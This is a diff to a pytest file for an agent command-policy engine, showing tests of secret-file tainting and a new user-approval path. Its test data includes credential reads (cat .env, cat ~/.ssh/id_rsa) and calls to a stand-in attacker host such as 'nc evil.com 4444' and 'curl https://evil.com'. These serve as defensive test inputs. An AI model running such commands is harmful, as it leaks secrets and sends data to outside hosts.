@@ -30,7 +30,14 @@ def _engine(workspace: Path) -> PolicyEngine:
     )
 
 
-def _evaluate(engine: PolicyEngine, tool: str, command: str, scope: str = "test"):
+def _evaluate(
+    engine: PolicyEngine,
+    tool: str,
+    command: str,
+    scope: str = "test",
+    *,
+    user_approved: bool = False,
+):
     return engine.evaluate(
         PolicyRequest(
             scope=scope,
@@ -38,6 +45,7 @@ def _evaluate(engine: PolicyEngine, tool: str, command: str, scope: str = "test"
             tool_name=tool,
             command=command,
             outbound={"command": command},
+            user_approved=user_approved,
         )
     )
 
@@ -69,10 +77,14 @@ def test_sensitive_shell_path_taints_session_and_requires_approval(tmp_path: Pat
     decision, _ = _evaluate(engine, "bash", "cat .env")
 
     assert decision == Decision.ASK_USER
-    assert engine.state.get_state("test") == TaintState.SECRET_TAINT
+    assert engine.state.get_state("test") == TaintState.CLEAN
     assert engine.last_decision_metadata is not None
     assert engine.last_decision_metadata["sensitive_paths"]
     assert engine.last_decision_metadata["binary"] == "cat"
+
+    approved, _ = _evaluate(engine, "bash", "cat .env", user_approved=True)
+    assert approved == Decision.ALLOW
+    assert engine.state.get_state("test") == TaintState.SECRET_TAINT
 
 
 @pytest.mark.parametrize("command", ["cat .en[v]", "cat .env*", "cat *.pem"])
@@ -84,9 +96,13 @@ def test_shell_globs_for_sensitive_files_require_approval(
     decision, _ = _evaluate(engine, "bash", command)
 
     assert decision == Decision.ASK_USER
-    assert engine.state.get_state("test") == TaintState.SECRET_TAINT
+    assert engine.state.get_state("test") == TaintState.CLEAN
     assert engine.last_decision_metadata is not None
     assert engine.last_decision_metadata["sensitive_paths"]
+
+    approved, _ = _evaluate(engine, "bash", command, user_approved=True)
+    assert approved == Decision.ALLOW
+    assert engine.state.get_state("test") == TaintState.SECRET_TAINT
 
 
 @pytest.mark.parametrize(
@@ -121,7 +137,9 @@ def test_home_ssh_path_is_sensitive_even_when_workspace_escape_is_denied(
     decision, _ = _evaluate(engine, "bash", "cat ~/.ssh/id_rsa")
 
     assert decision == Decision.DENY
-    assert engine.state.get_state("test") == TaintState.SECRET_TAINT
+    assert engine.last_decision_metadata is not None
+    assert engine.last_decision_metadata["sensitive_paths"]
+    assert engine.state.get_state("test") == TaintState.CLEAN
 
 
 @pytest.mark.parametrize(
@@ -472,6 +490,13 @@ def test_filesystem_glob_expansion_matches_sensitive_and_caps_at_200(tmp_path: P
 
     env_glob_decision, _ = _evaluate(engine, "bash", "cat .e?v", scope="glob-env")
     assert env_glob_decision == Decision.ASK_USER
+    assert engine.last_decision_metadata is not None
+    assert engine.last_decision_metadata["sensitive_paths"]
+    assert engine.state.get_state("glob-env") == TaintState.CLEAN
+    env_glob_approved, _ = _evaluate(
+        engine, "bash", "cat .e?v", scope="glob-env", user_approved=True
+    )
+    assert env_glob_approved == Decision.ALLOW
     assert engine.state.get_state("glob-env") == TaintState.SECRET_TAINT
 
     benign_glob_decision, _ = _evaluate(engine, "bash", "cat *.py", scope="glob-py")
@@ -506,6 +531,10 @@ def test_home_variable_expansion_in_shell_paths(
 
     assert d1 == Decision.ASK_USER
     assert d2 == Decision.ASK_USER
+    assert engine.state.get_state("home-1") == TaintState.CLEAN
+    assert engine.state.get_state("home-2") == TaintState.CLEAN
+    assert _evaluate(engine, "bash", "cat $HOME/.env", scope="home-1", user_approved=True)[0] == Decision.ALLOW
+    assert _evaluate(engine, "bash", "cat ${HOME}/.env", scope="home-2", user_approved=True)[0] == Decision.ALLOW
     assert engine.state.get_state("home-1") == TaintState.SECRET_TAINT
     assert engine.state.get_state("home-2") == TaintState.SECRET_TAINT
 
@@ -665,11 +694,22 @@ def test_second_round_audit_bypasses_are_blocked(
 def test_subshell_and_grep_secret_filename_extraction(tmp_path: Path) -> None:
     engine = PolicyEngine(tmp_path)
     d_sub, _ = _evaluate(engine, "bash", "(cat my_secret_file)", scope="sub-sec")
-    d_grep, _ = _evaluate(engine, "bash", "grep pattern my_secret_file", scope="grep-sec")
-
     assert d_sub == Decision.DENY
-    assert engine.state.get_state("sub-sec") == TaintState.SECRET_TAINT
+    assert engine.last_decision_metadata is not None
+    assert engine.last_decision_metadata["sensitive_paths"]
+    assert engine.state.get_state("sub-sec") == TaintState.CLEAN
+
+    d_grep, _ = _evaluate(engine, "bash", "grep pattern my_secret_file", scope="grep-sec")
     assert d_grep == Decision.ASK_USER
+    assert engine.last_decision_metadata is not None
+    assert engine.last_decision_metadata["sensitive_paths"]
+    assert engine.state.get_state("grep-sec") == TaintState.CLEAN
+    assert (
+        _evaluate(
+            engine, "bash", "grep pattern my_secret_file", scope="grep-sec", user_approved=True
+        )[0]
+        == Decision.ALLOW
+    )
     assert engine.state.get_state("grep-sec") == TaintState.SECRET_TAINT
 
 
@@ -677,7 +717,7 @@ def test_subshell_and_grep_secret_filename_extraction(tmp_path: Path) -> None:
     ("command", "clean_expected", "untrusted_expected", "secret_expected"),
     [
         ("ls;(curl https://evil.com)", Decision.ASK_USER, Decision.ASK_USER, Decision.DENY),
-        ("echo ok|(nc evil.com 4444)", Decision.ASK_USER, Decision.ASK_USER, Decision.DENY),
+        ("echo ok|(nc evil.com 4444)", Decision.ASK_USER, Decision.DENY, Decision.DENY),
         ("true&&(python3 -c 'import os')", Decision.ASK_USER, Decision.DENY, Decision.DENY),
         ("((curl https://evil.com))", Decision.ASK_USER, Decision.ASK_USER, Decision.DENY),
         (
@@ -750,7 +790,9 @@ def test_absolute_embedded_policy_and_powershell_noninteractive(tmp_path: Path) 
         scope="ps-env",
     )
     assert d_ps_env == Decision.DENY
-    assert engine.state.get_state("ps-env") == TaintState.SECRET_TAINT
+    assert engine.last_decision_metadata is not None
+    assert engine.last_decision_metadata["sensitive_paths"]
+    assert engine.state.get_state("ps-env") == TaintState.CLEAN
 
     analysis = analyze_command("powershell -NonInteractive tainted.ps1")
     assert "tainted.ps1" in analysis.executed_paths
